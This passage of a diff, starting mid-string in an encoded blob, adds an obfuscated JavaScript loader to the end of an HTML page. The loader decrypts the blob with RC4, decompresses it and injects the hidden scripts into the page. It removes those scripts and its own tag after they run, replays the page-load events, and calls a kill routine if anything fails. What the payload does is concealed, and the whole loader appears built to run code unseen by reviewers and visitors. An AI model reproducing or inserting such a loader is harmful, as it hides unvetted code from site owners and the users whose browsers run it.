i9PGaJGrCUgdkvldkeyFs7vTH/oyk0r7CqJKoIeLOgODYZDRhlRsBG0jydVqd/xCZ95kBgOO3UHw/TtfotaouoyTe+RgFM+t8qvlOR82KrWPsMEeHCxOKgcjg4f4zJ++S8Vvh1Ibmlc6SHlYJhLa+vnlRqDUnbMzxyhsM2LyOlvdEPH3yUFRFCcbeP0uJfVW+bQghJzdVTvQoOjfuNa3rrbcmdDlqwtNIjf89QaC0JBO9oDsC+Y8k7F13dzN1yuvL3XRaCHny9ZQAYmpeCCtyQZuaDx2w461JF0b0ikgb5AI9/t4QIi7Wcs+sskQ4fxJv0Lh6x97rmdfEBFGiHg0sOEWSOm0ABwHYNysVdu4SKKt+6ZkeylblxyRWOB4xK/gKUvhE6Y3MXXMGWsJdndYkn58zvZJEnVEFIVTBLwgjTFA3SY0OpDKBKJcc1AzP13AVrBfoC2dT76KcQjYXVEJ0qchrFSbKnGjenA6SnWq0cgaXDl579/5Yk65+09SexoWhA9z2Ey9nh7xEviYQy+9jvkzbWwSekPUSFftJYd4KPC8itcxc1INt4MB9Q/JVkDgN8P4MqEeAkvV4/ROw08xcwzV0z+AJ1bFDHVSsR9GF2zAa2NUw3Law2EB2ZfqIK5W9NyuNwT1KD/5i66yuEAGSStt84p2Cogjp6RSJj/WQwRCQN8kJtrdHmE5snVZ4xOiB/rtcoXpGKXZVe71KBnI9aaPOsN0mfsd1L2vioP/pLw==");
+  var _n=_p.length,_b=new Uint8Array(_n);
+  for(var _i=0;_i<_n;_i++)_b[_i]=_p.charCodeAt(_i);
+  _p=null;
+  var _k=new TextEncoder().encode(_c+"|"+_d([26, 122, 42, 121, 63, 63, 63, 106, 14, 44, 38, 25, 59, 38, 104, 123, 121, 123, 127, 109, 4, 40, 57, 5, 38, 42, 34]));
+  var _S=new Uint8Array(256),_j=0,_t;
+  for(var _i=0;_i<256;_i++)_S[_i]=_i;
+  for(var _i=0;_i<256;_i++){_j=(_j+_S[_i]+_k[_i%_k.length])&255;_t=_S[_i];_S[_i]=_S[_j];_S[_j]=_t;}
+  var _x=0,_y=0;
+  for(var _i=0;_i<_n;_i++){_x=(_x+1)&255;_y=(_y+_S[_x])&255;_t=_S[_x];_S[_x]=_S[_y];_S[_y]=_t;_b[_i]^=_S[(_S[_x]+_S[_y])&255];}
+  new Response(new Blob([_b]).stream().pipeThrough(new DecompressionStream("deflate-raw"))).text().then(function(_txt){
+    _b=null;
+    var _arr=JSON.parse(_txt);
+    _txt=null;
+    for(var _i=0;_i<_arr.length;_i++){
+      (function(_item){
+        var _sc=document.createElement("script");
+        if(_item[0])_sc.type="module";
+        _sc.textContent=_item[1];
+        document.body.appendChild(_sc);
+        if(!_item[0]){_sc.remove();}
+        else{setTimeout(function(){try{_sc.remove();}catch(_e){}},2500);}
+      })(_arr[_i]);
+    }
+    _arr=null;
+    if(document.readyState!=="loading"){
+      try{document.dispatchEvent(new Event("DOMContentLoaded"));}catch(_e){}
+      try{window.dispatchEvent(new Event("DOMContentLoaded"));}catch(_e){}
+    }
+    if(document.readyState==="complete"&&typeof window.onload==="function"){
+      try{window.onload();}catch(_e){}
+    }
+  }).catch(function(){_kill();});
+  try{if(document.currentScript)document.currentScript.remove();}catch(_e){}
+})();
+</script>
+</body>
+</html>
